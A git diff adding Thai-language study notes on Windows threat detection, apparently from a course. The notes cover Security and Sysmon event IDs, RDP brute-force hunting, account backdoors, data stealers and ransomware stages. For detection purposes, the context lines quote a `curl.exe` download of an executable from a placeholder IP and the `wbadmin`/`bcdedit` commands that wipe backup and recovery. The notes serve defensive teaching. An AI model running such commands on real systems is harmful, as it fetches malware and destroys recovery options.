@@ -67,6 +67,70 @@ log ของ Windows และการตามรอยการโจมต�
 Get-WinEvent -FilterHashtable @{LogName='Security'; Id=4625} -MaxEvents 50
 ```
 
+### เติมเต็มราย task
+
+#### Task 2 · ส่วนประกอบของ log หนึ่งรายการ
+
+| ส่วน | บอกอะไร |
+|---|---|
+| Log source | Security, System, Application ฯลฯ |
+| Event ID | ชนิดเหตุการณ์ |
+| Date and Time | เวลา (ตรวจ timezone) |
+| Keywords | สำเร็จหรือล้มเหลว (Audit Success/Failure) |
+| Details | ฟิลด์ผู้ใช้ process IP |
+
+ใช้กับ: สอบสวนเหตุ, ล่าภัย, ทำ alert · ใน Event Viewer ใช้ Filter Current Log กรองตาม Event ID
+
+#### Task 3 · ฟิลด์ใน 4624/4625
+
+| ฟิลด์ | ใช้ |
+|---|---|
+| Account Name | บัญชีที่ login |
+| Logon ID | ผูกกับ event อื่นใน session |
+| Logon Type | วิธีเข้า |
+| Source Network Address | IP ต้นทาง |
+| Workstation Name | ชื่อเครื่องต้นทาง (ปลอมได้) |
+
+ข้อจำกัด: ปริมาณมาก และบางฟิลด์ว่างหรือไม่สม่ำเสมอ
+
+หา RDP brute force: กรอง 4625 → ดู logon type 3/10 → IP ภายนอก → บัญชียอดนิยมอย่าง admin, helpdesk → มี 4624 ตามมาไหม
+
+#### Task 4 · อ่าน event จัดการผู้ใช้
+
+- **Subject** = ใครเป็นคนทำ ส่วน Target/Member = ใครถูกกระทำ
+- **4738** บัญชีถูกแก้ไข, **4733** ถูกนำออกจาก local group
+- สัญญาณอันตราย: สร้างบัญชีนอกเวลางาน, เปิดบัญชีที่ปิดไว้, reset รหัสบัญชีสิทธิ์สูง
+
+#### Task 5 · Sysmon ID 1 เทียบกับ 4688
+
+4688 ต้องเปิด audit และ command line เอง ข้อมูลน้อยกว่า
+
+| กลุ่มฟิลด์ของ Sysmon 1 | ตัวอย่าง |
+|---|---|
+| Process | ProcessId, Image, CommandLine |
+| Parent | ParentProcessId, ParentImage, ParentCommandLine |
+| Binary | Hashes, ข้อมูลผู้ผลิต, ลายเซ็น |
+| User | User, LogonId |
+
+สงสัยเมื่อ: รันจาก `C:\Temp`, `C:\Users\Public`, ชื่อสั้นหรือสุ่ม, parent ไม่สมเหตุผล
+
+#### Task 6 · Sysmon ไฟล์และเครือข่าย
+
+| Sysmon | เทียบ Security log | ใช้หา |
+|---|---|---|
+| 11 (file) | 4656/4663 | ไฟล์ `.exe/.bat/.ps1` ที่ถูกวาง |
+| 13 (registry) | 4657 | persistence |
+| 3 (network) | 5156 | port แปลกเช่น 4444 |
+| 22 (DNS) | ไม่มีตรง ๆ | domain ที่ถาม |
+
+ผูกกลับไปที่ process ด้วย ProcessId
+
+#### Task 7 · ข้อควรรู้ของประวัติ PowerShell
+
+- cmdlet ภายใน PowerShell ไม่สร้าง process ใหม่ Sysmon 1 จึงไม่เห็น
+- ไฟล์ประวัติแยกตามผู้ใช้ เก็บคำสั่งที่พิมพ์ใน console เมื่อกด Enter
+- ไม่เก็บ output และไม่เก็บเนื้อในของสคริปต์ที่รัน ต้องใช้ 4104
+
 ---
 
 ## 9.2 Windows Threat Detection 1 — Initial Access
@@ -94,6 +158,24 @@ browser/outlook ดาวน์โหลด invoice.zip
 - parent เป็น `explorer.exe`
 - ไฟล์ปลอมเป็นโฟลเดอร์หรือเอกสาร
 - ตามด้วยการคัดลอกตัวเองลง `%APPDATA%` และสร้าง persistence
+
+### เติมเต็มราย task
+
+#### Task 2 · สองทางหลักของ Initial Access
+
+| ทาง | ตัวอย่าง |
+|---|---|
+| บริการที่เปิดออกภายนอก | RDP, VPN, เว็บแอป |
+| อาศัยผู้ใช้ | phishing, ดาวน์โหลด, USB |
+
+#### Task 4 · นามสกุลที่รันได้
+
+นอกจาก `.exe` ยังมี `.com`, `.scr`, `.cpl` และมักซ่อนใน `.zip`
+
+#### Task 5 · ยืนยันการดาวน์โหลดและข้อสังเกตของ LNK
+
+- Sysmon 11 เห็นไฟล์จาก browser/outlook, Sysmon 15 เห็น stream `Zone.Identifier` บอกว่ามาจากอินเทอร์เน็ต
+- LNK ไม่ใช่โปรแกรม ใน log จะเห็น `explorer.exe` สร้าง `powershell.exe`/`cmd.exe` โดยตรง ไม่เห็นชื่อ `.lnk` ใน process นั้น ต้องจับคู่กับ event การสร้างไฟล์
 
 ---
 
@@ -124,6 +206,25 @@ curl.exe http://<ip>/a.exe -o a.exe
 ```
 จับด้วย Sysmon 1 (command line) + 3 (เครือข่าย) + 11 (ไฟล์ใหม่) + 22 (DNS)
 
+### เติมเต็มราย task
+
+#### Task 2 · ไฟล์ และวิธีที่ผู้โจมตีสั่งเครื่อง
+
+- สำรวจไฟล์: `dir`, `type`, `tree`, `Get-ChildItem`
+- ควบคุมเครื่องได้สองแบบ: นั่งผ่าน RDP (เห็นเป็น GUI) หรือสั่งผ่าน malware/C2 (เห็นเป็นคำสั่ง)
+
+#### Task 3 · Discovery ผ่าน GUI
+
+ผ่าน GUI จะไม่มีคำสั่ง แต่เห็น process เช่น `mmc.exe` (เปิด `lusrmgr.msc`, `services.msc`), `taskmgr.exe`, `control.exe`, `notepad.exe` เปิดไฟล์ โดย parent เป็น `explorer.exe`
+
+ผ่าน CMD ให้ไล่ parent ขึ้นไปจนเจอต้นทาง เช่น ไฟล์แนบที่เปิดจาก Desktop
+
+#### Task 5 · ตัวอย่างร่องรอย collection และ data stealer
+
+- เปิดไฟล์เอกสารลับ, คัดลอกโฟลเดอร์, `Compress-Archive`, `7z a`
+- **Data stealer** ทำอัตโนมัติ: อ่าน `Login Data` ของ browser, cookie, wallet แล้วบีบอัดส่งออกภายในไม่กี่วินาที
+- การส่งออก: HTTP POST, บริการแชร์ไฟล์, Telegram, FTP
+
 ---
 
 ## 9.4 Windows Threat Detection 3 — C2, Persistence, Impact
@@ -148,6 +249,27 @@ wbadmin delete catalog
 bcdedit /set {default} recoveryenabled no
 ```
 พบแบบนี้ให้ **escalate ด่วนที่สุดและกักกันเครื่อง**
+
+### เติมเต็มราย task
+
+#### Task 2 · โจมตีโดยไม่มี C2 และ C2 แบบง่าย
+
+- บางกรณีไม่ต้องมี C2: ผู้โจมตีนั่ง RDP เอง หรือ malware ทำงานจบในตัว (ขโมยแล้วส่งครั้งเดียว)
+- C2 แบบง่ายสุด: script วนถาม server ว่ามีคำสั่งไหม หรือ reverse shell
+
+#### Task 3 · ร่องรอย backdoor ด้วยบัญชี
+
+| ทำอะไร | Event ID |
+|---|---|
+| สร้างบัญชี | 4720 |
+| เพิ่มเข้า Administrators / Remote Desktop Users | 4732 |
+| reset รหัสบัญชีเก่าที่ไม่ใช้ | 4724 |
+
+อ่านให้ครบว่า **ใคร** ทำ **อะไร** กับ **บัญชีใด** จาก Logon ID ไหน
+
+#### Task 6 · ทำไมต้องฝังตัว และจุดจบของ ransomware
+
+ransomware ในองค์กรมักใช้เวลาหลายวัน: ฝังตัว → ยึดบัญชีโดเมน → กระจายไปทั่วผ่าน AD → ลบ backup → เข้ารหัสพร้อมกัน จับได้ตอน persistence หรือ discovery จะหยุดได้ก่อนเสียหาย
 
 ---
 
